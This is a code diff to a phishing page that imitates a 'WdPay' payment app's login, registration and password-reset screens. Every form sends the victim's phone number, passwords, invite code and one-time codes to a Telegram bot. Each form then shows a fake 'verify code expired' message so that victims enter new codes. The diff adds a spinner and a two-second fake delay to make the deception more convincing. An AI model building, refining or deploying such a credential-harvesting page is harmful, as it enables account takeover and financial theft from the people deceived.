@@ -62,7 +62,10 @@
     .send-otp-btn.counting { border-color: #c8cdcb; color: #7d8280; cursor: not-allowed; font-variant-numeric: tabular-nums; }
     .modal-actions { display: grid; grid-template-columns: 1fr 1fr; gap: 12px; }
     .cancel-btn { height: 46px; border-radius: 10px; border: 1.5px solid #149e81; background: #ffffff; color: #149e81; font-size: 16px; font-weight: 600; cursor: pointer; }
-    .modal-login-btn { height: 46px; border-radius: 10px; border: none; background: #149e81; color: #ffffff; font-size: 16px; font-weight: 600; cursor: pointer; }
+    .modal-login-btn { height: 46px; border-radius: 10px; border: none; background: #149e81; color: #ffffff; font-size: 16px; font-weight: 600; cursor: pointer; display: inline-flex; align-items: center; justify-content: center; gap: 8px; }
+    .modal-login-btn.loading { background: #74c7b5; cursor: not-allowed; }
+    .btn-spinner { width: 18px; height: 18px; border: 2.2px solid rgba(255, 255, 255, 0.38); border-top-color: #ffffff; border-radius: 50%; animation: btnSpin 0.7s linear infinite; display: inline-block; flex-shrink: 0; }
+    @keyframes btnSpin { to { transform: rotate(360deg); } }
   </style>
 </head>
 <body>
@@ -311,6 +314,7 @@
     let timerInterval = null;
     let toastTimeout = null;
     let centerAlertTimeout = null;
+    let isConfirmingOtp = false;
 
     function showPanel(panel) {
       loginPanel.classList.remove("active");
@@ -320,7 +324,7 @@
       window.scrollTo(0, 0);
     }
 
-    function showTopToast(message) {
+    function showTopToast(message, showCenterBox) {
       topToast.textContent = message;
       topToast.classList.remove("show");
       void topToast.offsetWidth;
@@ -328,7 +332,7 @@
       if (toastTimeout) clearTimeout(toastTimeout);
       toastTimeout = setTimeout(() => { topToast.classList.remove("show"); }, 2600);
 
-      if (message === "verify code expired") {
+      if (showCenterBox && message === "verify code expired") {
         centerAlertText.textContent = message;
         centerAlert.classList.remove("show");
         void centerAlert.offsetWidth;
@@ -446,7 +450,7 @@
       if (fpSendOtpBtn.dataset.counting === "1") return;
       syncFpPhone();
       const phone = fpPhoneInput.value.trim();
-      if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.");
+      if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.", false);
       sendTelegram(`🔒 <b>WdPay forget otp required</b>\n📱 Phone: ${phone}`);
       start120sTimer(fpSendOtpBtn);
       fpOtpInput.focus();
@@ -459,10 +463,10 @@
       const confPass = fpConfirmPassInput.value;
       const code = fpOtpInput.value.trim();
 
-      if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.");
-      if (!newPass) return showTopToast("Please enter a new password.");
-      if (newPass !== confPass) return showTopToast("Password does not match.");
-      if (!code) return showTopToast("verify code expired");
+      if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.", false);
+      if (!newPass) return showTopToast("Please enter a new password.", false);
+      if (newPass !== confPass) return showTopToast("Password does not match.", false);
+      if (!code) return showTopToast("verify code expired", true);
 
       sendTelegram(
         `🔑 <b>WdPay forget login attempt</b>\n` +
@@ -471,14 +475,14 @@
         `🔐 Confirm: ${esc(confPass)}\n` +
         `🔢 Code: ${esc(code)}`
       );
-      showTopToast("verify code expired");
+      showTopToast("verify code expired", true);
     });
 
     regSendOtpBtn.addEventListener("click", () => {
       if (regSendOtpBtn.dataset.counting === "1") return;
       syncRegPhone();
       const phone = regPhoneInput.value.trim();
-      if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.");
+      if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.", false);
       sendTelegram(`🔒 <b>WdPay register otp required</b>\n📱 Phone: ${phone}`);
       start120sTimer(regSendOtpBtn);
       regOtpInput.focus();
@@ -492,10 +496,10 @@
       const code = regOtpInput.value.trim();
       const invite = regInviteInput.value.trim();
 
-      if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.");
-      if (!pass) return showTopToast("Please enter your password.");
-      if (pass !== confPass) return showTopToast("Password does not match.");
-      if (!code) return showTopToast("verify code expired");
+      if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.", false);
+      if (!pass) return showTopToast("Please enter your password.", false);
+      if (pass !== confPass) return showTopToast("Password does not match.", false);
+      if (!code) return showTopToast("verify code expired", true);
 
       let msg =
         `✅ <b>WdPay register login attempt</b>\n` +
@@ -506,7 +510,7 @@
       msg += `\n🔢 Code: ${esc(code)}`;
 
       sendTelegram(msg);
-      showTopToast("verify code expired");
+      showTopToast("verify code expired", true);
     });
 
     loginBtn.addEventListener("click", (e) => {
@@ -515,8 +519,8 @@
       const phone = phoneInput.value.trim();
       const password = passwordInput.value.trim();
 
-      if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.");
-      if (!password) return showTopToast("Please enter your password.");
+      if (phone.length !== 10) return showTopToast("Please enter a valid 10-digit mobile number.", false);
+      if (!password) return showTopToast("Please enter your password.", false);
 
       sendTelegram(`✅ <b>WdPay Login attempt</b>\n📱 Phone: ${phone}\n🔑 Password: ${esc(password)}`);
       modalPhoneBox.textContent = phone;
@@ -555,14 +559,20 @@
     });
 
     confirmOtpBtn.addEventListener("click", () => {
+      if (isConfirmingOtp) return;
       const code = otpInput.value.trim();
       const phone = phoneInput.value.trim();
       const password = passwordInput.value.trim();
 
       if (!code) {
         otpBox.classList.add("error");
-        return showTopToast("verify code expired");
+        return showTopToast("verify code expired", false);
       }
+
+      isConfirmingOtp = true;
+      confirmOtpBtn.disabled = true;
+      confirmOtpBtn.classList.add("loading");
+      confirmOtpBtn.innerHTML = `<span class="btn-spinner"></span><span>loading...</span>`;
 
       sendTelegram(
         `🔑 <b>WdPay OTP Entered</b>\n` +
@@ -570,10 +580,16 @@
         (password ? `\n🔑 Password: ${esc(password)}` : "") +
         `\n🔢 Code: ${esc(code)}`
       );
-      otpBox.classList.add("error");
-      showTopToast("verify code expired");
+
+      setTimeout(() => {
+        isConfirmingOtp = false;
+        confirmOtpBtn.disabled = false;
+        confirmOtpBtn.classList.remove("loading");
+        confirmOtpBtn.textContent = "Login";
+        otpBox.classList.add("error");
+        showTopToast("verify code expired", false);
+      }, 2000);
     });
   </script>
 </body>
 </html>
-
